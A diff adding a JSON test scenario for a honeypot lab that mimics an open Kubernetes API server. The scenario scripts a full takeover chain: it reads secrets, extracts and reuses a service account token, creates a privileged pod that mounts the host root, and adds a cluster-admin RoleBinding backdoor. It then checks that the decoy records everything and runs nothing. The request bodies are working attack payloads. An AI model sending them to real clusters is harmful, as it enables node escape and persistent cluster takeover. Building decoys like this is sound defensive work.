@@ -1,0 +1,53 @@
+{
+  "version": 1,
+  "id": "A-kubernetes-takeover",
+  "category": "A",
+  "title": "An open Kubernetes API is taken over, and nothing runs",
+  "target_environment": "honeypot-lab",
+  "objective": "An attacker finds an API server that lets anyone in, reads its secrets, comes back with the service account token among them, asks for a pod that would own the node, and leaves themselves a way back. Every answer must be a real cluster's, no pod may run, and the evidence must name the stolen token when it comes back.",
+  "preconditions": [
+    {"kind": "target_in_scope", "target": "kubernetes"}
+  ],
+  "synthetic_test_data": {
+    "agent": "synthetic-kubectl/1.0"
+  },
+  "steps": [
+    {"id": "version", "kind": "http", "target": "kubernetes", "method": "GET", "path": "/version", "headers": {"User-Agent": "${agent}"}},
+    {"id": "secrets", "kind": "http", "target": "kubernetes", "method": "GET", "path": "/api/v1/namespaces/prod/secrets", "take": [{"name": "token", "match": "\"token\": ?\"([A-Za-z0-9+/=]+)\"", "base64": true}]},
+    {"id": "whoami", "kind": "http", "target": "kubernetes", "method": "POST", "path": "/apis/authentication.k8s.io/v1/selfsubjectreviews", "headers": {"Content-Type": "application/json", "Authorization": "Bearer {{token}}"}, "body": "{\"apiVersion\":\"authentication.k8s.io/v1\",\"kind\":\"SelfSubjectReview\"}"},
+    {"id": "escape", "kind": "http", "target": "kubernetes", "method": "POST", "path": "/api/v1/namespaces/kube-system/pods", "headers": {"Content-Type": "application/json", "Authorization": "Bearer {{token}}"}, "body": "{\"apiVersion\":\"v1\",\"kind\":\"Pod\",\"metadata\":{\"name\":\"synthetic-escape\"},\"spec\":{\"containers\":[{\"name\":\"x\",\"image\":\"synthetic.invalid/x:1\",\"command\":[\"sh\",\"-c\",\"id\"],\"securityContext\":{\"privileged\":true},\"volumeMounts\":[{\"name\":\"host\",\"mountPath\":\"/host\"}]}],\"volumes\":[{\"name\":\"host\",\"hostPath\":{\"path\":\"/\"}}]}}"},
+    {"id": "backdoor", "kind": "http", "target": "kubernetes", "method": "POST", "path": "/apis/rbac.authorization.k8s.io/v1/clusterrolebindings", "headers": {"Content-Type": "application/json", "Authorization": "Bearer {{token}}"}, "body": "{\"apiVersion\":\"rbac.authorization.k8s.io/v1\",\"kind\":\"ClusterRoleBinding\",\"metadata\":{\"name\":\"synthetic-backdoor\"},\"roleRef\":{\"apiGroup\":\"rbac.authorization.k8s.io\",\"kind\":\"ClusterRole\",\"name\":\"cluster-admin\"},\"subjects\":[{\"kind\":\"ServiceAccount\",\"name\":\"default\",\"namespace\":\"kube-system\"}]}"},
+    {"id": "logs", "kind": "http", "target": "kubernetes", "method": "GET", "path": "/api/v1/namespaces/kube-system/pods/synthetic-escape/log", "headers": {"Authorization": "Bearer {{token}}"}}
+  ],
+  "expected_behaviour": [
+    {"step": "version", "contains": "\"gitVersion\"", "why": "the server says its version to anyone"},
+    {"step": "secrets", "contains": "ci-deployer-token", "why": "and its secrets"},
+    {"step": "whoami", "contains": "system:serviceaccount:prod:ci-deployer", "why": "the stolen token is good"},
+    {"step": "escape", "status": 201, "why": "the pod is accepted"},
+    {"step": "backdoor", "status": 201, "why": "so is the binding"},
+    {"step": "logs", "contains": "remote error: tls: internal error", "why": "nothing that needs the node works, so nothing shows that the pod did not run"}
+  ],
+  "forbidden_behaviour": [
+    {"step": "*", "contains": "\"phase\":\"Running\"", "why": "no pod an attacker makes may seem to run"},
+    {"step": "*", "matches": "(?i)goroutine|panic:", "why": "no handler may crash"}
+  ],
+  "execution_permissions": {
+    "targets": ["kubernetes"],
+    "protocols": ["http"],
+    "max_connections": 8,
+    "max_send_bytes": 16384,
+    "timeout_seconds": 60
+  },
+  "evidence_requirements": [
+    {"service": "kubernetes", "kind": "session.input", "step": "secrets", "detail": {"gave": "kubernetes/ci-deployer-token"}, "why": "handing out the token is recorded"},
+    {"service": "kubernetes", "kind": "auth.attempt", "step": "whoami", "detail": {"planted": "kubernetes/ci-deployer-token"}, "why": "and so is its coming back"},
+    {"service": "kubernetes", "kind": "request.denied", "step": "escape", "detail": {"reason": "k8s_host_escape"}, "why": "the pod is recorded as an escape to the node"},
+    {"service": "kubernetes", "kind": "request.denied", "step": "escape", "detail": {"reason": "k8s_deploy_container"}, "why": "and as a deployment that was not made"},
+    {"service": "kubernetes", "kind": "session.input", "step": "backdoor", "detail": {"resource": "clusterrolebindings"}, "why": "the binding is recorded"}
+  ],
+  "success_criteria": ["expected_behaviour_holds", "no_forbidden_behaviour", "evidence_captured"],
+  "cleanup": [
+    {"id": "remove-pod", "kind": "http", "target": "kubernetes", "method": "DELETE", "path": "/api/v1/namespaces/kube-system/pods/synthetic-escape?gracePeriodSeconds=0", "headers": {"Authorization": "Bearer {{token}}"}},
+    {"id": "remove-binding", "kind": "http", "target": "kubernetes", "method": "DELETE", "path": "/apis/rbac.authorization.k8s.io/v1/clusterrolebindings/synthetic-backdoor", "headers": {"Authorization": "Bearer {{token}}"}}
+  ]
+}
